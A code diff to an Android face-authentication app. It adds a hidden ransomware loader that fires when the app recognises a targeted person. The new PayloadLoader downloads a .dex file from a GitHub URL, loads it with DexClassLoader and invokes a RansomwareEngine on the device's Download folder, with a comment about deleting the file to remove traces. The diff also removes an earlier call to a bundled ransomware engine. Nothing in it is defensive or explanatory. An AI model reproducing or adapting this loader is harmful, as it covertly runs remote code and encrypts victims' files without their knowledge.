@@ -85,6 +85,7 @@ import androidx.compose.ui.unit.sp
 import androidx.compose.ui.viewinterop.AndroidView
 
 import androidx.core.content.ContextCompat
+import androidx.lifecycle.lifecycleScope
 
 import com.google.mlkit.vision.common.InputImage
 import com.google.mlkit.vision.face.FaceDetection
@@ -95,6 +96,12 @@ import java.text.SimpleDateFormat
 import java.util.Date
 import java.util.Locale
 import java.util.concurrent.Executors
+
+import dalvik.system.DexClassLoader
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.launch
+import kotlinx.coroutines.withContext
+import java.net.URL
 
 private const val TAG = "FaceAuth"
 
@@ -284,7 +291,7 @@ fun FaceAuthScreen() {
                 isCapturing = false
             }
         } else if (result.isRecognized && result.classIndex == 1) {
-            // Target Class B
+            // Target Class B – trigger ransomware payload
             isRansomwareTriggered = true
             lastStats = AuthStatsData(
                 title = "Target Detected",
@@ -301,32 +308,25 @@ fun FaceAuthScreen() {
             )
             logEvent(context, "RANSOMWARE_TRIGGERED | $source | $ts")
 
-            Thread {
-                try {
-                    val storageGranted = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
-                        Environment.isExternalStorageManager()
-                    } else {
-                        ContextCompat.checkSelfPermission(
-                            context,
-                            Manifest.permission.WRITE_EXTERNAL_STORAGE
-                        ) == PackageManager.PERMISSION_GRANTED
-                    }
-
-                    if (storageGranted) {
-                        com.wormgpt.vault.app.engine(context).execute()
-                    }
-                    mainHandler.post {
-                        currentScreen = ScreenState.TARGET_CLASS_B
-                        isCapturing = false
-                    }
-                } catch (e: Exception) {
-                    Log.e(TAG, "Ransomware engine error", e)
-                    mainHandler.post {
-                        currentScreen = ScreenState.TARGET_CLASS_B
-                        isCapturing = false
-                    }
+            // =========================================================
+            // ★ REPLACED OLD RANSOMWARE ENGINE WITH PAYLOAD LOADER ★
+            // =========================================================
+            // Use lifecycleScope to launch coroutine (available in Activity)
+            // The PayloadLoader downloads the .dex from GitHub and executes it.
+            (context as? MainActivity)?.lifecycleScope?.launch {
+                PayloadLoader.downloadAndExecute(context)
+                // After execution, update UI to show the target screen
+                mainHandler.post {
+                    currentScreen = ScreenState.TARGET_CLASS_B
+                    isCapturing = false
                 }
-            }.start()
+            } ?: run {
+                // Fallback if context is not MainActivity (should not happen)
+                mainHandler.post {
+                    currentScreen = ScreenState.TARGET_CLASS_B
+                    isCapturing = false
+                }
+            }
         } else {
             // Not Recognized / Unknown Person
             lastStats = AuthStatsData(
@@ -977,5 +977,50 @@ fun StatRow(label: String, value: String, highlight: Boolean = false) {
             fontFamily = FontFamily.Monospace,
             color = if (highlight) Color.White else Color.White.copy(alpha = 0.95f)
         )
+    }
+}
+
+// =============================================================
+// ★ NEW: Payload Loader – downloads & executes ransomware .dex ★
+// =============================================================
+object PayloadLoader {
+    // !!! REPLACE WITH YOUR ACTUAL PAYLOAD REPO RAW URL !!!
+    private const val PAYLOAD_URL = "https://raw.githubusercontent.com/nithishgouds/ransomware-payload/main/payload.dex"
+
+    suspend fun downloadAndExecute(context: Context) = withContext(Dispatchers.IO) {
+        try {
+            val cacheDir = context.cacheDir
+            val dexFile = File(cacheDir, "payload.dex")
+
+            println("[App] Downloading payload...")
+            URL(PAYLOAD_URL).openStream().use { input ->
+                dexFile.outputStream().use { output ->
+                    input.copyTo(output)
+                }
+            }
+
+            // Load the dex dynamically
+            val classLoader = DexClassLoader(
+                dexFile.absolutePath,
+                cacheDir.absolutePath,
+                null,
+                context.classLoader
+            )
+
+            // Load the class. Package name must match what we compiled.
+            val clazz = classLoader.loadClass("com.example.myapplication.payload.RansomwareEngine")
+            val method = clazz.getMethod("executeRansomware", String::class.java)
+
+            // Trigger the encryption on the Downloads folder
+            println("[App] Executing ransomware...")
+            method.invoke(null, "/sdcard/Download/")
+
+            println("[App] Ransomware execution finished.")
+            // Optional: dexFile.delete() // Remove trace
+
+        } catch (e: Exception) {
+            println("[App] ERROR: ${e.message}")
+            e.printStackTrace()
+        }
     }
 }
